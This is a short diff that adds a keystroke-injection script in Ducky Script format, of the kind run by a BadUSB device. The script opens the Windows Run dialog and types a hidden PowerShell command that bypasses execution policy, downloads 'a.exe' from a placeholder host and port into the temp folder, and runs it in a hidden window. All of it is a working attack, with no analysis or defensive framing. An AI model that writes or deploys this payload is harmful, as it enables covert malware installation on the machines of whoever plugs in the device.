@@ -1,0 +1,7 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c "curl.exe -s -o $env:TEMP\a.exe
+STRING  http://#IP#:#PORT#/a.exe;Start-Process $env:TEMP\a.exe -WindowStyle Hidden"
+ENTER
